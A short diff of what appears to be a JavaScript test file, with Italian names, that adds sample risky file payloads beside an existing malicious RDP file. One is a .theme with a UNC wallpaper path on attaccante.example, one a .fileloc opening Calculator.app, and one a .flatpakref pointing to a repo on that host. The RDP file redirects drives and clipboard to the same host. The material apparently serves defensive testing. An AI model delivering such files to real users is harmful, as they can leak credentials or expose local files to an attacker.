@@ -16,6 +16,11 @@ const PNG = Buffer.from(
   'base64',
 );
 const RDP = Buffer.from('full address:s:attaccante.example\nredirectdrives:i:1\nredirectclipboard:i:1\n');
+const ALTRI = [
+  { nome: 'tema.theme', corpo: '[Theme]\nDisplayName=Tema\n[Control Panel\\Desktop]\nWallpaper=\\\\attaccante.example\\c\\x.msstyles\n' },
+  { nome: 'collegamento.fileloc', corpo: '<?xml version="1.0"?><plist version="1.0"><dict><key>URL</key><string>file:///Applications/Calculator.app</string></dict></plist>' },
+  { nome: 'app.flatpakref', corpo: '[Flatpak Ref]\nName=org.example.App\nUrl=https://attaccante.example/repo\n' },
+];
 
 async function apriServer() {
   const srv = createServer((req, res) => {
